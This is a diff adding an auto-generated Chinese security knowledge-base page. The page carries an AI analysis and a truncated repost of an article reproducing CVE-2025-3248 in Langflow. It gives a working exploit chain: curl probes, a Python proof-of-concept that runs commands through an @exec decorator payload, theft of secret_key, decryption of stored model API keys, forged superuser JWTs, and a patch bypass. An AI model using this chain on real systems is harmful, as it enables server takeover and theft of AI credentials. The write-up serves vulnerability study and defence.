@@ -1,0 +1,275 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>CVE-2025-3248 Langflow 未授权代码执行漏洞分析与利用链构造 - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>CVE-2025-3248 Langflow 未授权代码执行漏洞分析与利用链构造</h1>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-11-27
+ · 作者：野指针 · <a href="https://xz.aliyun.com/news/93492" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">AI专栏</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">AI安全</span>：AI攻击        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">【攻击事件背景】CVE-2025-3248（GHSA-rvqx-wpfh-mfx7）是 LLM 应用可视化构建平台 Langflow 的未授权任意代码执行漏洞。Langflow 运行实例中集中存放 OpenAI、Anthropic 模型密钥、流程配置与数据库凭据等高价值 AI 资产。漏洞出在 /api/v1/validate/code 接口：该接口在编辑器中本应只做代码语法校验，却既不要求登录，又会真实执行提交的 Python 代码，最终一个匿名 HTTP 请求可转化为 is_superuser 为 true 的超管权限。受影响范围为 1.3.0 之前版本，修复 PR #6911 随 1.3.0 发布，改动仅为该路由增加登录依赖。
+
+【时间线】文章发布于 2026-11-27，文中实验路径（exp-langflow-20261123）显示复现工作完成于 2026-11-23；漏洞影响 Langflow 1.3.0 之前全部版本；1.3.0 通过为 validate 路由签名添加 CurrentActiveUser 依赖封堵匿名入口，但 utils/validate.py 中的执行逻辑未做任何改动。
+
+【攻击原理】其一，FastAPI 鉴权依赖函数签名注入，1.2.0 的 validate 路由签名仅有 code 参数、缺少 CurrentActiveUser 依赖，导致匿名可达；其二，validate_code 函数先 ast.parse 再遍历顶层节点，对 FunctionDef 节点执行 compile 加 exec；其三，利用装饰器表达式在函数定义求值阶段先于函数体执行的特性，以 @exec(...) 形式构造载荷，使代码在『校验』阶段被执行，而函数体本身无执行机会；其四，异常字符串经 function.errors 原样回传响应体，形成免反弹 shell 的命令回显通道；其五，平台 secret_key 一钥两用——既作 Fernet 密钥加密模型凭据，又作 HS256 密钥签发 JWT，窃取该密钥即同时获得离线解密能力与伪造令牌能力，是整条利用链得以串联的关键关节。
+
+【攻击详情】完整利用链分六步：① 匿名探测：/api/v1/version 获取版本，variables 与 whoami 接口返回 403 证明鉴权体系生效，而 validate/code 匿名直达函数体；② RCE：装饰器载荷内嵌 base64 编码命令，经 subprocess 执行后以异常回显带出结果，执行身份为 uid=1000(user) gid=0(root)，组权限可读密钥与数据库文件；③ 窃取 secret_key：读取 /app/data/.cache/langflow/secret_key（43 字符）；④ 拖库：langflow.db 位于 site-packages 内，利用 sqlite3 backup API 在线导出合并 WAL 的完整一致快照（2711552 字节），规避直接拷贝文件导致的数据缺失或库损坏；⑤ 离线解密：Fernet 密钥需补齐 base64 padding（43 补至 44 字符）后解密库中模型凭据密文，得到 OpenAI/Anthropic API key 明文，等于交出平台接入的全部大模型账单权限；⑥ 伪造超管 JWT：payload 需 sub（库中 id 为去连字符的 32 位十六进制，需转回标准 UUID 格式）、type 为 access、exp 三字段，缺 type 即 401；签名后两个原本 403 的接口同时放行且 is_superuser 为 true，全程零登录。备选路径为读取容器主进程环境变量中的超管账号口令直接登录。补丁绕过分析：1.3.0 仅在路由签名添加 CurrentActiveUser，utils/validate.py 中 ast.parse/compile/exec 三步逻辑两版 md5 相同、逐字未变，普通低权限登录用户打该接口仍返回 200 并回显执行结果；当管理员开启 NEW_USER_IS_ACTIVE 时注册即生效，形成『自助注册 + 低权限账号触发 RCE』的绕过链。此外 AUTO_LOGIN 源码默认值为 True，演示环境常开启，开启时匿名请求本身即超管身份，会掩盖漏洞真实影响。
+
+【攻击特征】(1) 未授权（pre-auth）远程代码执行，无需任何凭据即可触发；(2) 代码经 exec 在内存中执行、命令结果经异常回显通道带出，无需反弹 shell 与文件落地；(3) 利用链闭环完整：匿名请求→RCE→密钥与数据库窃取→离线解密凭据→伪造超管令牌，服务端全程仅收到四个请求（探活、取密钥、拖库、验身份），解密与令牌伪造均在本地离线完成，流量特征极小、隐蔽性高；(4) 攻击目标为 AI 基础设施，直接危害 AI 资产——模型 API 密钥、LLM 流程配置（单套可达约 217KiB）、超管口令哈希与全量数据库；(5) 一钥两用的密钥复用设计缺陷放大单点泄露影响；(6) 补丁不彻底——仅封堵匿名入口而保留代码执行逻辑，鉴权后的低权限用户仍可利用，属于典型的『修复只堵一半』案例。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-21T09:29:45</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <div class="analysis" style="white-space:pre-wrap;">一个不需要登录就能执行任意 Python 代码的接口，最后拿到了超管令牌。
+漏洞概要
+Langflow 是拼 LLM 应用的可视化平台，一个跑着的实例里存的东西很杂：OpenAI、Anthropic 的模型密钥，一堆流程配置，还有连数据库的账号。
+这个洞出在
+/api/v1/validate/code
+。它在编辑器里只干一件事，检查用户写的代码有没有语法错；但它不要求登录，而且提交上来的 Python 会被真的执行一遍。
+命令执行拿到的身份是
+uid=1000(user)
+，位置却很好：平台的
+secret_key
+和
+langflow.db
+在同一个文件系统里，权限都能读。
+secret_key
+一条字符串两用，既做 Fernet 密钥加密模型凭据，又做 HS256 密钥签发 JWT。把它和数据库一起搬走，模型密钥可以离线解开，管理员令牌可以自己签。
+于是一个匿名 HTTP 请求，最后变成
+is_superuser: true
+。
+编号与影响范围以官方公告为准：
+GHSA-rvqx-wpfh-mfx7
+，受影响的是 1.3.0 之前的版本。
+修复 PR 是
+#6911
+，随
+1.3.0
+发布，改动是给这个路由加一个登录依赖。
+漏洞复现
+起环境
+uname -r; grep PRETTY_NAME /etc/os-release; docker --version
+sudo docker image inspect --format &#39;{{.RepoTags}} {{index .RepoDigests 0}}&#39; langflowai/langflow:1.2.0 langflowai/langflow:1.3.0
+跑起来的是四个容器。
+langflow-auth
+是 1.2.0 加严格鉴权，宿主机 7860，漏洞本体在它身上复现；
+langflow-130
+是 1.3.0 同样加严格鉴权，宿主 7861，用来确认补丁拦在哪一层；
+langflow-auto
+是 1.2.0 且把
+LANGFLOW_AUTO_LOGIN
+设成
+true
+，宿主 7862，验证这个开关打开之后匿名请求本身是什么身份；
+langflow-open
+是 1.3.0 且把
+LANGFLOW_NEW_USER_IS_ACTIVE
+设成
+true
+，宿主 7863，验证自助注册加自签令牌这条绕过。
+官方镜像单容器，端口 7860，
+AUTO_LOGIN
+关掉。这个开关在演示环境里常被打开，打开等于所有人都是超管，漏洞的后果会被它盖住，也不代表真实部署。
+docker run -d --name langflow-auth -p 7860:7860 \
+  -e LANGFLOW_AUTO_LOGIN=false \
+  -e LANGFLOW_NEW_USER_IS_ACTIVE=false \
+  -e LANGFLOW_SUPERUSER=admin \
+  -e LANGFLOW_SUPERUSER_PASSWORD=&#39;Admin@12345&#39; \
+  langflowai/langflow:1.2.0
+四个请求解决：版本、两个该保护的接口、一个不该公开的接口。
+curl -s http://127.0.0.1:7860/api/v1/version; echo
+curl -s -o /dev/null -w &#39;GET /api/v1/variables/ -&gt; %{http_code}\n&#39; http://127.0.0.1:7860/api/v1/variables/
+curl -s -o /dev/null -w &#39;GET /api/v1/users/whoami -&gt; %{http_code}\n&#39; http://127.0.0.1:7860/api/v1/users/whoami
+两个该保护的接口都回 403，说明鉴权这套东西在干活。可
+/api/v1/validate/code
+挂在同一套路由上，却直接进了函数体：
+curl -s -X POST http://127.0.0.1:7860/api/v1/validate/code -H &#39;Content-Type: application/json&#39; -d &#39;{&#34;code&#34;:&#34;def f():\n    pass\n&#34;}&#39; -w &#39;\nHTTP %{http_code}\n&#39;
+代码被解析过一遍，请求没在门口被拦。
+一条命令执行代码
+把代码塞进一个&#34;合法函数&#34;最省事的写法是装饰器。
+ast.parse
+只看语法树，装饰器表达式属于
+FunctionDef
+的一部分，编译执行时先于函数体求值，于是
+@exec(&#34;...&#34;)
+既过了解析，也让代码在校验阶段跑了一遍。
+这个结论是靠对照试出来的。同样一条
+id
+命令换三种摆法，一次打三个请求：
+python3 poc/rce_body.py
+第 1 种把命令写在函数体里，函数没人调用，不跑；第 2 种在函数体里加了顶层调用，编译阶段同样不进入函数体，也不跑；只有第 3 种把命令放进装饰器表达式，回显出现在
+function.errors
+里。函数体在这条链上没有执行机会，能执行的位置只有装饰器。
+客户端不长，核心是构造这样一段函数，把命令 base64 之后塞进 exec 的字符串，再从响应体的
+function.errors
+里取回显：
+poc/rce.py
+#!/usr/bin/env python3
+&#34;&#34;&#34;CVE-2025-3248 验证客户端：向 /api/v1/validate/code 投递代码并在 errors 中回显执行结果&#34;&#34;&#34;
+import base64
+import sys
+
+import requests
+
+TARGET = &#34;http://127.0.0.1:7860&#34;
+
+def rce(cmd: str) -&gt; str:
+    b64 = base64.b64encode(cmd.encode()).decode()
+    inner = (
+        &#34;import base64,subprocess,tempfile;&#34;
+        &#34;p=tempfile.mktemp();&#34;
+        &#34;open(p,&#39;wb&#39;).write(base64.b64decode(&#39;%s&#39;));&#34;
+        &#34;r=subprocess.run([&#39;sh&#39;,p],capture_output=True);&#34;
+        &#34;raise Exception(r.stdout.decode(&#39;utf-8&#39;,&#39;replace&#39;)+r.stderr.decode(&#39;utf-8&#39;,&#39;replace&#39;))&#34;
+    ) % b64
+    code = &#39;@exec(&#34;%s&#34;)\ndef poc():\n    pass\n&#39; % inner
+    r = requests.post(TARGET + &#34;/api/v1/validate/code&#34;, json={&#34;code&#34;: code}, timeout=180)
+    errs = r.json().get(&#34;functi
+...(正文已截断，完整内容请查看原文)</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
